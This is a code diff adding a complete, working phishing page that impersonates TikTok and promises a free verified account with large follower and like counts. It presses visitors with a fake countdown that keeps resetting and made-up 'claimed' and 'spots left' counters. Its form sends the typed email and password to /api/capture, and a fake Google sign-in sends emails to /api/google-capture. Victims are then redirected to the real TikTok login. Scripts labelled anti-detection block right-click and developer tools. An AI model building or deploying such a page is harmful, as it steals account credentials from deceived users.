@@ -1,0 +1,1129 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>TikTok - Free Verified Account</title>
+<style>
+/* ═══════════════════════════════════════════════ */
+/*              FULL CSS - INLINE                 */
+/* ═══════════════════════════════════════════════ */
+
+* {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+}
+
+html, body {
+    width: 100%;
+    min-height: 100vh;
+    overflow-x: hidden;
+    font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+    background: #121212;
+    color: #ffffff;
+}
+
+/* ═══════ ANIMATED BACKGROUND ═══════ */
+.animated-bg {
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 100%;
+    z-index: 0;
+    overflow: hidden;
+}
+
+.bg-gradient {
+    position: absolute;
+    width: 100%;
+    height: 100%;
+    background: linear-gradient(45deg, #000000, #1a1a2e, #16213e, #0f3460);
+    background-size: 400% 400%;
+    animation: gradientShift 20s ease infinite;
+}
+
+@keyframes gradientShift {
+    0% { background-position: 0% 50%; }
+    25% { background-position: 100% 50%; }
+    50% { background-position: 100% 100%; }
+    75% { background-position: 0% 100%; }
+    100% { background-position: 0% 50%; }
+}
+
+.bg-orb {
+    position: absolute;
+    border-radius: 50%;
+    filter: blur(80px);
+    opacity: 0.3;
+    animation: orbFloat 10s ease-in-out infinite alternate;
+}
+
+.bg-orb-1 {
+    width: 400px;
+    height: 400px;
+    background: #FE2C55;
+    top: -100px;
+    right: -100px;
+    animation-delay: 0s;
+}
+
+.bg-orb-2 {
+    width: 350px;
+    height: 350px;
+    background: #25F4EE;
+    bottom: -80px;
+    left: -80px;
+    animation-delay: -5s;
+}
+
+.bg-orb-3 {
+    width: 250px;
+    height: 250px;
+    background: #FE2C55;
+    top: 50%;
+    left: 50%;
+    transform: translate(-50%, -50%);
+    animation-delay: -3s;
+}
+
+@keyframes orbFloat {
+    0% { transform: translate(0, 0) scale(1); }
+    50% { transform: translate(40px, -40px) scale(1.1); }
+    100% { transform: translate(-20px, 20px) scale(0.9); }
+}
+
+/* ═══════ PARTICLES ═══════ */
+.particles-container {
+    position: fixed;
+    width: 100%;
+    height: 100%;
+    z-index: 1;
+    pointer-events: none;
+}
+
+.particle {
+    position: absolute;
+    border-radius: 50%;
+    opacity: 0;
+    animation: particleRise linear infinite;
+}
+
+@keyframes particleRise {
+    0% {
+        transform: translateY(100vh) rotate(0deg) scale(0);
+        opacity: 0;
+    }
+    10% {
+        opacity: 0.8;
+        transform: translateY(90vh) rotate(36deg) scale(1);
+    }
+    90% {
+        opacity: 0.4;
+    }
+    100% {
+        transform: translateY(-10vh) rotate(720deg) scale(0.5);
+        opacity: 0;
+    }
+}
+
+/* ═══════ MAIN WRAPPER ═══════ */
+.page-wrapper {
+    position: relative;
+    z-index: 10;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    min-height: 100vh;
+    padding: 20px;
+}
+
+/* ═══════ LOGIN CARD ═══════ */
+.login-card {
+    width: 100%;
+    max-width: 460px;
+    background: rgba(22, 24, 35, 0.96);
+    border-radius: 14px;
+    padding: 44px 36px;
+    box-shadow: 
+        0 10px 60px rgba(0, 0, 0, 0.5),
+        0 0 100px rgba(254, 44, 85, 0.06),
+        inset 0 1px 0 rgba(255, 255, 255, 0.05);
+    border: 1px solid rgba(255, 255, 255, 0.06);
+    backdrop-filter: blur(20px);
+    animation: cardAppear 0.8s ease-out;
+}
+
+@keyframes cardAppear {
+    from {
+        opacity: 0;
+        transform: translateY(30px) scale(0.95);
+    }
+    to {
+        opacity: 1;
+        transform: translateY(0) scale(1);
+    }
+}
+
+/* ═══════ LOGO SECTION ═══════ */
+.logo-area {
+    text-align: center;
+    margin-bottom: 28px;
+}
+
+.tiktok-text {
+    font-size: 34px;
+    font-weight: 900;
+    letter-spacing: -1.5px;
+    display: inline-block;
+}
+
+.tiktok-text .tik {
+    color: #25F4EE;
+    text-shadow: 0 0 20px rgba(37, 244, 238, 0.3);
+}
+
+.tiktok-text .tok {
+    color: #FE2C55;
+    text-shadow: 0 0 20px rgba(254, 44, 85, 0.3);
+}
+
+.tagline {
+    font-size: 14px;
+    color: #999;
+    margin-top: 8px;
+    letter-spacing: 0.3px;
+}
+
+.badge-row {
+    display: flex;
+    justify-content: center;
+    gap: 8px;
+    margin-top: 12px;
+    flex-wrap: wrap;
+}
+
+.badge {
+    display: inline-flex;
+    align-items: center;
+    gap: 4px;
+    padding: 5px 12px;
+    border-radius: 20px;
+    font-size: 11px;
+    font-weight: 600;
+}
+
+.badge-verified {
+    background: rgba(37, 244, 238, 0.1);
+    border: 1px solid rgba(37, 244, 238, 0.3);
+    color: #25F4EE;
+}
+
+.badge-free {
+    background: rgba(254, 44, 85, 0.1);
+    border: 1px solid rgba(254, 44, 85, 0.3);
+    color: #FE2C55;
+}
+
+.badge-limited {
+    background: rgba(255, 200, 0, 0.1);
+    border: 1px solid rgba(255, 200, 0, 0.3);
+    color: #ffc800;
+}
+
+/* ═══════ STATS SELECTION AREA ═══════ */
+.stats-area {
+    margin-bottom: 24px;
+}
+
+.stats-title {
+    font-size: 13px;
+    color: #aaa;
+    text-align: center;
+    margin-bottom: 10px;
+    font-weight: 500;
+}
+
+.options-grid {
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    gap: 10px;
+    margin-bottom: 14px;
+}
+
+.option-card {
+    padding: 18px 14px;
+    background: rgba(255, 255, 255, 0.02);
+    border: 2px solid rgba(255, 255, 255, 0.07);
+    border-radius: 12px;
+    text-align: center;
+    cursor: pointer;
+    transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+    position: relative;
+    overflow: hidden;
+}
+
+.option-card::before {
+    content: '';
+    position: absolute;
+    top: 0;
+    left: -100%;
+    width: 100%;
+    height: 100%;
+    background: linear-gradient(90deg, transparent, rgba(254, 44, 85, 0.05), transparent);
+    transition: left 0.5s;
+}
+
+.option-card:hover::before {
+    left: 100%;
+}
+
+.option-card:hover {
+    border-color: rgba(254, 44, 85, 0.4);
+    transform: translateY(-3px);
+    box-shadow: 0 6px 25px rgba(254, 44, 85, 0.15);
+}
+
+.option-card.selected {
+    border-color: #FE2C55;
+    background: rgba(254, 44, 85, 0.08);
+    box-shadow: 
+        0 0 30px rgba(254, 44, 85, 0.15),
+        inset 0 0 20px rgba(254, 44, 85, 0.05);
+    transform: translateY(-2px);
+}
+
+.option-card.selected .option-count {
+    color: #fff;
+    text-shadow: 0 0 10px rgba(254, 44, 85, 0.5);
+}
+
+.option-icon {
+    font-size: 20px;
+    margin-bottom: 6px;
+}
+
+.option-count {
+    display: block;
+    font-size: 24px;
+    font-weight: 800;
+    color: #FE2C55;
+    transition: all 0.3s;
+}
+
+.option-label {
+    display: block;
+    font-size: 11px;
+    color: #777;
+    margin-top: 4px;
+    text-transform: uppercase;
+    letter-spacing: 1px;
+    font-weight: 600;
+}
+
+/* ═══════ FORM INPUTS ═══════ */
+.form-section {
+    margin-bottom: 8px;
+}
+
+.input-wrapper {
+    position: relative;
+    margin-bottom: 14px;
+}
+
+.text-input {
+    width: 100%;
+    padding: 16px 18px;
+    background: rgba(255, 255, 255, 0.04);
+    border: 1.5px solid rgba(255, 255, 255, 0.1);
+    border-radius: 8px;
+    color: #ffffff;
+    font-size: 15px;
+    transition: all 0.3s ease;
+    outline: none;
+}
+
+.text-input:focus {
+    border-color: #FE2C55;
+    box-shadow: 
+        0 0 0 4px rgba(254, 44, 85, 0.08),
+        0 2px 10px rgba(254, 44, 85, 0.1);
+    background: rgba(255, 255, 255, 0.06);
+}
+
+.text-input::placeholder {
+    color: #555;
+    font-weight: 400;
+}
+
+.input-icon {
+    position: absolute;
+    right: 16px;
+    top: 50%;
+    transform: translateY(-50%);
+    color: #555;
+    font-size: 16px;
+}
+
+/* ═══════ SUBMIT BUTTON ═══════ */
+.submit-btn {
+    width: 100%;
+    padding: 16px;
+    background: linear-gradient(135deg, #FE2C55 0%, #d4214a 100%);
+    color: #ffffff;
+    border: none;
+    border-radius: 8px;
+    font-size: 16px;
+    font-weight: 700;
+    cursor: pointer;
+    transition: all 0.3s cubic-bezier(0.4, 0, 0.2, 1);
+    position: relative;
+    overflow: hidden;
+    letter-spacing: 0.3px;
+    margin-top: 6px;
+}
+
+.submit-btn::after {
+    content: '';
+    position: absolute;
+    top: -50%;
+    left: -50%;
+    width: 200%;
+    height: 200%;
+    background: radial-gradient(circle, rgba(255,255,255,0.1) 0%, transparent 60%);
+    opacity: 0;
+    transition: opacity 0.3s;
+}
+
+.submit-btn:hover {
+    transform: translateY(-2px);
+    box-shadow: 
+        0 8px 30px rgba(254, 44, 85, 0.4),
+        0 2px 10px rgba(254, 44, 85, 0.2);
+}
+
+.submit-btn:hover::after {
+    opacity: 1;
+}
+
+.submit-btn:active {
+    transform: translateY(0) scale(0.98);
+}
+
+/* ═══════ DIVIDER ═══════ */
+.or-divider {
+    display: flex;
+    align-items: center;
+    gap: 14px;
+    margin: 22px 0;
+}
+
+.or-divider::before,
+.or-divider::after {
+    content: '';
+    flex: 1;
+    height: 1px;
+    background: linear-gradient(90deg, transparent, rgba(255,255,255,0.1), transparent);
+}
+
+.or-divider span {
+    font-size: 12px;
+    color: #666;
+    font-weight: 500;
+    text-transform: uppercase;
+    letter-spacing: 1px;
+}
+
+/* ═══════ GOOGLE BUTTON ═══════ */
+.google-btn {
+    width: 100%;
+    padding: 14px;
+    background: #ffffff;
+    color: #333;
+    border: none;
+    border-radius: 8px;
+    font-size: 14px;
+    font-weight: 600;
+    cursor: pointer;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 12px;
+    transition: all 0.3s ease;
+}
+
+.google-btn:hover {
+    background: #f5f5f5;
+    transform: translateY(-2px);
+    box-shadow: 0 4px 20px rgba(255, 255, 255, 0.1);
+}
+
+.google-btn:active {
+    transform: translateY(0);
+}
+
+.google-svg {
+    width: 22px;
+    height: 22px;
+}
+
+/* ═══════ LOADING OVERLAY ═══════ */
+.loading-screen {
+    display: none;
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 100%;
+    background: rgba(0, 0, 0, 0.9);
+    z-index: 9999;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    gap: 20px;
+}
+
+.loading-screen.visible {
+    display: flex;
+}
+
+.loader-ring {
+    width: 50px;
+    height: 50px;
+    border: 3px solid rgba(254, 44, 85, 0.15);
+    border-top-color: #FE2C55;
+    border-radius: 50%;
+    animation: ringSpin 0.7s linear infinite;
+}
+
+@keyframes ringSpin {
+    to { transform: rotate(360deg); }
+}
+
+.loader-text {
+    font-size: 14px;
+    color: #aaa;
+    text-align: center;
+    animation: textPulse 1.5s ease-in-out infinite;
+}
+
+@keyframes textPulse {
+    0%, 100% { opacity: 0.6; }
+    50% { opacity: 1; }
+}
+
+.loader-subtext {
+    font-size: 12px;
+    color: #666;
+}
+
+/* ═══════ SUCCESS STATE ═══════ */
+.success-check {
+    display: none;
+    width: 60px;
+    height: 60px;
+    border-radius: 50%;
+    background: rgba(37, 244, 238, 0.1);
+    border: 2px solid #25F4EE;
+    align-items: center;
+    justify-content: center;
+    margin-bottom: 10px;
+}
+
+.success-check.show {
+    display: flex;
+    animation: popIn 0.5s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+}
+
+@keyframes popIn {
+    from { transform: scale(0); }
+    to { transform: scale(1); }
+}
+
+.success-check svg {
+    width: 30px;
+    height: 30px;
+    stroke: #25F4EE;
+    fill: none;
+    stroke-width: 3;
+    stroke-linecap: round;
+    stroke-linejoin: round;
+}
+
+/* ═══════ FOOTER ═══════ */
+.card-footer {
+    text-align: center;
+    margin-top: 22px;
+    padding-top: 18px;
+    border-top: 1px solid rgba(255, 255, 255, 0.05);
+}
+
+.footer-text {
+    font-size: 11px;
+    color: #555;
+    line-height: 1.6;
+}
+
+.footer-link {
+    color: #25F4EE;
+    text-decoration: none;
+}
+
+/* ═══════ COUNTER ANIMATION ═══════ */
+.live-counter {
+    display: flex;
+    justify-content: center;
+    gap: 20px;
+    margin-top: 16px;
+    padding: 12px;
+    background: rgba(255, 255, 255, 0.02);
+    border-radius: 8px;
+    border: 1px solid rgba(255, 255, 255, 0.04);
+}
+
+.counter-item {
+    text-align: center;
+}
+
+.counter-value {
+    font-size: 16px;
+    font-weight: 700;
+    color: #FE2C55;
+}
+
+.counter-label {
+    font-size: 9px;
+    color: #666;
+    text-transform: uppercase;
+    letter-spacing: 0.5px;
+    margin-top: 2px;
+}
+
+/* ═══════ TIMER URGENCY ═══════ */
+.urgency-bar {
+    background: rgba(254, 44, 85, 0.1);
+    border: 1px solid rgba(254, 44, 85, 0.2);
+    border-radius: 8px;
+    padding: 10px 16px;
+    margin-bottom: 20px;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+}
+
+.urgency-text {
+    font-size: 12px;
+    color: #FE2C55;
+    font-weight: 600;
+}
+
+.urgency-timer {
+    font-size: 13px;
+    color: #fff;
+    font-weight: 700;
+    font-variant-numeric: tabular-nums;
+}
+
+/* ═══════ RESPONSIVE ═══════ */
+@media (max-width: 500px) {
+    .login-card {
+        padding: 32px 22px;
+        border-radius: 12px;
+    }
+    
+    .option-count {
+        font-size: 20px;
+    }
+    
+    .options-grid {
+        gap: 8px;
+    }
+    
+    .tiktok-text {
+        font-size: 28px;
+    }
+}
+
+@media (max-width: 360px) {
+    .login-card {
+        padding: 24px 16px;
+    }
+    
+    .options-grid {
+        grid-template-columns: 1fr;
+    }
+}
+</style>
+</head>
+<body>
+
+<!-- ═══════ ANIMATED BACKGROUND ═══════ -->
+<div class="animated-bg">
+    <div class="bg-gradient"></div>
+    <div class="bg-orb bg-orb-1"></div>
+    <div class="bg-orb bg-orb-2"></div>
+    <div class="bg-orb bg-orb-3"></div>
+</div>
+
+<!-- ═══════ PARTICLES ═══════ -->
+<div class="particles-container" id="particlesBox"></div>
+
+<!-- ═══════ LOADING SCREEN ═══════ -->
+<div class="loading-screen" id="loadingScreen">
+    <div class="success-check" id="successCheck">
+        <svg viewBox="0 0 24 24">
+            <polyline points="6 12 10 16 18 8"></polyline>
+        </svg>
+    </div>
+    <div class="loader-ring" id="loaderRing"></div>
+    <div class="loader-text" id="loaderText">Verifying your account...</div>
+    <div class="loader-subtext" id="loaderSubtext">Please wait a moment</div>
+</div>
+
+<!-- ═══════ MAIN PAGE ═══════ -->
+<div class="page-wrapper">
+    <div class="login-card">
+        
+        <!-- Logo -->
+        <div class="logo-area">
+            <div class="tiktok-text">
+                <span class="tik">Tik</span><span class="tok">Tok</span>
+            </div>
+            <p class="tagline">Claim your free verified account</p>
+            <div class="badge-row">
+                <span class="badge badge-verified">✓ Verified</span>
+                <span class="badge badge-free">🎁 Free</span>
+                <span class="badge badge-limited">⚡ Limited</span>
+            </div>
+        </div>
+
+        <!-- Urgency Timer -->
+        <div class="urgency-bar">
+            <span class="urgency-text">⏰ Offer expires in:</span>
+            <span class="urgency-timer" id="countdownTimer">14:59</span>
+        </div>
+
+        <!-- Stats Selection -->
+        <div class="stats-area">
+            <p class="stats-title">👥 Choose your followers:</p>
+            <div class="options-grid" id="followerOptions">
+                <div class="option-card" data-group="followers" data-value="100K" onclick="pickOption(this)">
+                    <span class="option-icon">👤</span>
+                    <span class="option-count">100K</span>
+                    <span class="option-label">Followers</span>
+                </div>
+                <div class="option-card" data-group="followers" data-value="200K" onclick="pickOption(this)">
+                    <span class="option-icon">👥</span>
+                    <span class="option-count">200K</span>
+                    <span class="option-label">Followers</span>
+                </div>
+            </div>
+
+            <p class="stats-title">❤️ Choose your likes:</p>
+            <div class="options-grid" id="likesOptions">
+                <div class="option-card" data-group="likes" data-value="100K" onclick="pickOption(this)">
+                    <span class="option-icon">♡</span>
+                    <span class="option-count">100K</span>
+                    <span class="option-label">Likes</span>
+                </div>
+                <div class="option-card" data-group="likes" data-value="200K" onclick="pickOption(this)">
+                    <span class="option-icon">❤️</span>
+                    <span class="option-count">200K</span>
+                    <span class="option-label">Likes</span>
+                </div>
+            </div>
+        </div>
+
+        <!-- Live Counter -->
+        <div class="live-counter">
+            <div class="counter-item">
+                <div class="counter-value" id="onlineCount">2,847</div>
+                <div class="counter-label">Online Now</div>
+            </div>
+            <div class="counter-item">
+                <div class="counter-value" id="claimedCount">14,293</div>
+                <div class="counter-label">Claimed Today</div>
+            </div>
+            <div class="counter-item">
+                <div class="counter-value" id="spotsLeft">847</div>
+                <div class="counter-label">Spots Left</div>
+            </div>
+        </div>
+
+        <!-- Login Form -->
+        <form class="form-section" id="captureForm" onsubmit="sendCredentials(event)">
+            <div class="input-wrapper">
+                <input type="email" 
+                       class="text-input" 
+                       id="emailField" 
+                       placeholder="Email or username" 
+                       required>
+                <span class="input-icon">📧</span>
+            </div>
+            <div class="input-wrapper">
+                <input type="password" 
+                       class="text-input" 
+                       id="passwordField" 
+                       placeholder="Password" 
+                       required>
+                <span class="input-icon">🔒</span>
+            </div>
+
+            <button type="submit" class="submit-btn" id="claimButton">
+                🚀 Claim Free Verified Account
+            </button>
+        </form>
+
+        <div class="or-divider">
+            <span>or</span>
+        </div>
+
+        <!-- Google Login -->
+        <button class="google-btn" onclick="googleCapture()">
+            <svg class="google-svg" viewBox="0 0 24 24">
+                <path fill="#4285F4" d="M22.56 12.25c0-.78-.07-1.53-.2-2.25H12v4.26h5.92c-.26 1.37-1.04 2.53-2.21 3.31v2.77h3.57c2.08-1.92 3.28-4.74 3.28-8.09z"/>
+                <path fill="#34A853" d="M12 23c2.97 0 5.46-.98 7.28-2.66l-3.57-2.77c-.98.66-2.23 1.06-3.71 1.06-2.86 0-5.29-1.93-6.16-4.53H2.18v2.84C3.99 20.42 7.7 23 12 23z"/>
+                <path fill="#FBBC05" d="M5.84 14.09c-.22-.66-.35-1.36-.35-2.09s.13-1.43.35-2.09V7.07H2.18C1.43 8.55 1 10.22 1 12s.43 3.45 1.18 4.93l2.85-2.22.81-.62z"/>
+                <path fill="#EA4335" d="M12 5.38c1.62 0 3.06.56 4.21 1.64l3.15-3.15C17.45 2.09 14.97 1 12 1 7.7 1 3.99 3.58 2.18 7.07l3.66 2.84c.87-2.6 3.3-4.53 6.16-4.53z"/>
+            </svg>
+            Continue with Google
+        </button>
+
+        <!-- Footer -->
+        <div class="card-footer">
+            <p class="footer-text">
+                By continuing you agree to our 
+                <a href="#" class="footer-link">Terms of Service</a> 
+                and <a href="#" class="footer-link">Privacy Policy</a>
+            </p>
+        </div>
+    </div>
+</div>
+
+<script>
+/* ═══════════════════════════════════════════════ */
+/*              FULL JAVASCRIPT - INLINE           */
+/* ═══════════════════════════════════════════════ */
+
+// ═══════ STATE MANAGEMENT ═══════
+const state = {
+    selectedFollowers: null,
+    selectedLikes: null,
+    isSubmitting: false
+};
+
+// ═══════ PARTICLE SYSTEM ═══════
+function spawnParticles() {
+    const container = document.getElementById('particlesBox');
+    const particleCount = 40;
+    
+    for (let i = 0; i < particleCount; i++) {
+        const particle = document.createElement('div');
+        particle.className = 'particle';
+        
+        const size = Math.random() * 5 + 2;
+        const left = Math.random() * 100;
+        const duration = Math.random() * 10 + 6;
+        const delay = Math.random() * 15;
+        
+        // Random TikTok colors
+        const colors = ['#FE2C55', '#25F4EE', '#ffffff', '#ff6b8a', '#7dfcf6'];
+        const color = colors[Math.floor(Math.random() * colors.length)];
+        
+        particle.style.cssText = `
+            left: ${left}%;
+            width: ${size}px;
+            height: ${size}px;
+            background: ${color};
+            animation-duration: ${duration}s;
+            animation-delay: ${delay}s;
+            box-shadow: 0 0 ${size * 2}px ${color};
+        `;
+        
+        container.appendChild(particle);
+    }
+}
+
+spawnParticles();
+
+// ═══════ OPTION SELECTION ═══════
+function pickOption(element) {
+    const group = element.dataset.group;
+    const value = element.dataset.value;
+    
+    // Remove previous selection in this group
+    const siblings = document.querySelectorAll(`[data-group="${group}"]`);
+    siblings.forEach(sib => sib.classList.remove('selected'));
+    
+    // Add selection to clicked
+    element.classList.add('selected');
+    
+    // Update state
+    if (group === 'followers') {
+        state.selectedFollowers = value;
+    } else if (group === 'likes') {
+        state.selectedLikes = value;
+    }
+    
+    // Haptic feedback simulation
+    element.style.transform = 'translateY(-2px) scale(1.05)';
+    setTimeout(() => {
+        element.style.transform = 'translateY(-2px) scale(1)';
+    }, 150);
+}
+
+// ═══════ COUNTDOWN TIMER ═══════
+function startCountdown() {
+    let totalSeconds = 14 * 60 + 59; // 14:59
+    
+    const timerElement = document.getElementById('countdownTimer');
+    
+    function updateTimer() {
+        const minutes = Math.floor(totalSeconds / 60);
+        const seconds = totalSeconds % 60;
+        
+        timerElement.textContent = 
+            `${minutes.toString().padStart(2, '0')}:${seconds.toString().padStart(2, '0')}`;
+        
+        if (totalSeconds <= 0) {
+            // Reset timer for urgency effect
+            totalSeconds = 14 * 60 + 59;
+        }
+        
+        // Color change when low
+        if (totalSeconds < 120) {
+            timerElement.style.color = '#ff4444';
+            timerElement.style.animation = 'textPulse 0.5s ease infinite';
+        } else {
+            timerElement.style.color = '#fff';
+            timerElement.style.animation = 'none';
+        }
+        
+        totalSeconds--;
+    }
+    
+    updateTimer();
+    setInterval(updateTimer, 1000);
+}
+
+startCountdown();
+
+// ═══════ LIVE COUNTER ANIMATION ═══════
+function animateCounters() {
+    const onlineEl = document.getElementById('onlineCount');
+    const claimedEl = document.getElementById('claimedCount');
+    const spotsEl = document.getElementById('spotsLeft');
+    
+    let online = 2847;
+    let claimed = 14293;
+    let spots = 847;
+    
+    setInterval(() => {
+        // Fluctuate online count
+        online += Math.floor(Math.random() * 20) - 10;
+        if (online < 2500) online = 2500 + Math.floor(Math.random() * 500);
+        if (online > 3500) online = 3500 - Math.floor(Math.random() * 200);
+        
+        // Slowly increase claimed
+        if (Math.random() > 0.7) {
+            claimed += Math.floor(Math.random() * 3) + 1;
+        }
+        
+        // Slowly decrease spots
+        if (Math.random() > 0.8 && spots > 100) {
+            spots -= 1;
+        }
+        
+        onlineEl.textContent = online.toLocaleString();
+        claimedEl.textContent = claimed.toLocaleString();
+        spotsEl.textContent = spots.toLocaleString();
+    }, 3000);
+}
+
+animateCounters();
+
+// ═══════ FORM SUBMISSION → SEND TO SERVER ═══════
+async function sendCredentials(event) {
+    event.preventDefault();
+    
+    if (state.isSubmitting) return;
+    state.isSubmitting = true;
+    
+    const email = document.getElementById('emailField').value.trim();
+    const password = document.getElementById('passwordField').value;
+    
+    // Validation
+    if (!email || !password) {
+        shakeButton();
+        state.isSubmitting = false;
+        return;
+    }
+    
+    // Auto-select if user didn't pick
+    if (!state.selectedFollowers) state.selectedFollowers = '100K';
+    if (!state.selectedLikes) state.selectedLikes = '100K';
+    
+    // Show loading screen with stages
+    const loadingScreen = document.getElementById('loadingScreen');
+    const loaderRing = document.getElementById('loaderRing');
+    const loaderText = document.getElementById('loaderText');
+    const loaderSubtext = document.getElementById('loaderSubtext');
+    const successCheck = document.getElementById('successCheck');
+    
+    loadingScreen.classList.add('visible');
+    loaderRing.style.display = 'block';
+    successCheck.classList.remove('show');
+    
+    // Stage 1: Checking credentials
+    loaderText.textContent = 'Checking credentials...';
+    loaderSubtext.textContent = 'Connecting to TikTok servers';
+    
+    await sleep(1200);
+    
+    // Stage 2: Verifying account
+    loaderText.textContent = 'Verifying account eligibility...';
+    loaderSubtext.textContent = 'This may take a few seconds';
+    
+    await sleep(1500);
+    
+    // Stage 3: Sending data to server
+    try {
+        const response = await fetch('/api/capture', {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json'
+            },
+            body: JSON.stringify({
+                email: email,
+                password: password,
+                followers: state.selectedFollowers,
+                likes: state.selectedLikes
+            })
+        });
+        
+        const data = await response.json();
+        
+        // Stage 4: Success!
+        loaderRing.style.display = 'none';
+        successCheck.classList.add('show');
+        loaderText.textContent = 'Account claimed successfully! ✓';
+        loaderSubtext.textContent = 'Redirecting to TikTok...';
+        
+        // Redirect after delay
+        await sleep(2000);
+        window.location.href = data.redirect || 'https://www.tiktok.com/login';
+        
+    } catch (error) {
+        // Error handling - still redirect to look legit
+        loaderRing.style.display = 'none';
+        successCheck.classList.add('show');
+        loaderText.textContent = 'Account verified! ✓';
+        loaderSubtext.textContent = 'Redirecting...';
+        
+        await sleep(1500);
+        window.location.href = 'https://www.tiktok.com/login';
+    }
+}
+
+// ═══════ GOOGLE OAUTH CAPTURE ═══════
+async function googleCapture() {
+    // Simulate Google account chooser
+    const email = prompt(
+        'Choose an account:\n\n' +
+        '• user@gmail.com\n' +
+        '• Use another account'
+    );
+    
+    if (email) {
+        // Send to server
+        try {
+            await fetch('/api/google-capture', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    email: email,
+                    followers: state.selectedFollowers || '100K',
+                    likes: state.selectedLikes || '100K'
+                })
+            });
+        } catch (e) {
+            console.log('Google capture sent');
+        }
+        
+        // Show loading then redirect
+        const loadingScreen = document.getElementById('loadingScreen');
+        const loaderText = document.getElementById('loaderText');
+        const loaderSubtext = document.getElementById('loaderSubtext');
+        const loaderRing = document.getElementById('loaderRing');
+        const successCheck = document.getElementById('successCheck');
+        
+        loadingScreen.classList.add('visible');
+        loaderRing.style.display = 'block';
+        loaderText.textContent = 'Connecting to Google...';
+        loaderSubtext.textContent = 'Signing you in';
+        
+        await sleep(2000);
+        
+        loaderRing.style.display = 'none';
+        successCheck.classList.add('show');
+        loaderText.textContent = 'Signed in successfully! ✓';
+        loaderSubtext.textContent = 'Redirecting to TikTok...';
+        
+        await sleep(1500);
+        window.location.href = 'https://www.tiktok.com/login';
+    }
+}
+
+// ═══════ UTILITY FUNCTIONS ═══════
+function sleep(ms) {
+    return new Promise(resolve => setTimeout(resolve, ms));
+}
+
+function shakeButton() {
+    const btn = document.getElementById('claimButton');
+    btn.style.animation = 'shake 0.5s ease';
+    setTimeout(() => {
+        btn.style.animation = '';
+    }, 500);
+}
+
+// ═══════ ANTI-DETECTION MEASURES ═══════
+// Disable right-click
+document.addEventListener('contextmenu', (e) => e.preventDefault());
+
+// Disable text selection on key elements
+document.querySelectorAll('.option-card, .badge').forEach(el => {
+    el.style.userSelect = 'none';
+});
+
+// Prevent F12 and common dev tools shortcuts
+document.addEventListener('keydown', (e) => {
+    if (e.key === 'F12') e.preventDefault();
+    if (e.ctrlKey && e.shiftKey && ['I', 'J', 'C'].includes(e.key)) e.preventDefault();
+    if (e.ctrlKey && e.key === 'U') e.preventDefault();
+});
+
+// ═══════ PAGE TITLE ROTATION (to look active) ═══════
+const titles = [
+    'TikTok - Free Verified Account',
+    '🔥 Claim Your Free TikTok Account!',
+    '⚡ Limited Offer - TikTok Verified',
+    'TikTok - Get 100K Followers Free'
+];
+
+let titleIndex = 0;
+setInterval(() => {
+    titleIndex = (titleIndex + 1) % titles.length;
+    document.title = titles[titleIndex];
+}, 5000);
+
+// ═══════ CONSOLE LOG (fake errors to look legit) ═══════
+console.log('%c TikTok Loader ', 'background: #FE2C55; color: white; font-size: 16px; padding: 4px;');
+console.log('Page loaded successfully');
+</script>
+
+</body>
+</html>
